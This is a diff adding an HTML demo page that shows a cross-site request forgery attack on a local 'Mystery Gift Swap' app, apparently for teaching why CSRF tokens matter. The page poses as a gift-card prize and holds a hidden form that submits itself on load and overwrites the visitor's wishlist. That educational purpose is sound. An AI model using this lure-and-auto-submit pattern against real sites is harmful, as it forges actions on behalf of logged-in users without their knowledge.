@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<!--
+  DEMO ONLY - this is NOT part of the Mystery Gift Swap app.
+  It pretends to be a harmless "prize" page on another site (http://127.0.0.1:8000).
+  When it loads, a hidden form secretly sends a POST to our app's /wishlist page.
+  If the visitor is logged in to the gift swap, their browser adds their login
+  cookie automatically, so without CSRF protection their wishlist gets replaced
+  with "Socks. Only socks." CSRF tokens stop this, because this page can't know
+  the secret token that our real forms carry.
+  Run it with: python -m http.server 8000 --bind 127.0.0.1 --directory attacker_site
+-->
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>You won!</title>
+</head>
+<body style="font-family: sans-serif; text-align: center; padding-top: 4rem;">
+  <h1>You won a free gift card! 🎁</h1>
+  <p>Please wait while we load your prize…</p>
+
+  <!-- The hidden attack: a form aimed at our app, using the real field name "wishlist" -->
+  <form id="attack" action="http://127.0.0.1:5000/wishlist" method="post" style="display: none;">
+    <input type="hidden" name="wishlist" value="Socks. Only socks.">
+  </form>
+
+  <!-- Send the form automatically as soon as the page loads -->
+  <script>
+    document.getElementById("attack").submit();
+  </script>
+</body>
+</html>
